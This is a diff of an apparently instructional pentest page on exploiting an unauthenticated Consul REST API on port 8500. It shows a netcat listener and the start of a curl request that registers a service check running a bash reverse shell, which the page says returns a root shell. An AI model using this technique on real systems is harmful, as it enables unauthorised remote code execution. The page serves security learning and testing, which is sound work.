@@ -1,12 +1,13 @@
 ---
 icon: server
+description: Consul REST API exposure and malicious service check registration for reverse shell execution.
 ---
 
 # Consul - 8500
 
 ### Discovery of Port 8500 (Consul)
 
-Looking at the open ports, we spotted port **8500**, which corresponds to the Consul web interface.
+Port **8500** exposes the Consul web interface.
 
 <figure><img src="../.gitbook/assets/image (2973).png" alt=""><figcaption></figcaption></figure>
 
@@ -20,19 +21,19 @@ curl 127.0.0.1:8500/ui/
 
 #### Verifying Access to the REST API
 
-We tested Consul's REST API to see if it was accessible without authentication:
+Test whether Consul's REST API is accessible without authentication:
 
 ```bash
 curl http://127.0.0.1:8500/v1/agent/self
 ```
 
-We got a response confirming that the API was open.
+The response confirms that the API is exposed.
 
 ### Exploitation via a Malicious Check
 
 {% embed url="https://www.exploit-db.com/exploits/51117" %}
 
-We registered a service with a malicious check using a bash command to open a reverse shell to our machine:
+Register a service with a malicious check that runs a bash reverse shell:
 
 ```bash
 nc -lvnp 4444
@@ -40,7 +41,7 @@ nc -lvnp 4444
 
 #### Registering a service with a malicious check
 
-Consul allows you to dynamically register services via an HTTP request. We exploit this to create a "check" which executes a bash command.
+Consul allows dynamic service registration through HTTP requests. Abuse this behavior to create a check that executes a bash command.
 
 ```bash
 curl -X PUT http://127.0.0.1:8500/v1/agent/service/register -d '{
@@ -58,6 +59,6 @@ Payload behavior:
 * `Check.Args[]`: contains a bash command that opens a **reverse shell**.
 * `Interval`: sets an automatic execution every 10 seconds.
 
-By running this payload we managed to get a root shell.
+Running this payload returns a root shell.
 
 <figure><img src="../.gitbook/assets/{ECA0A6E5-FC3C-4FE7-BFB8-AF9E5F0EEC6F}.png" alt=""><figcaption></figcaption></figure>
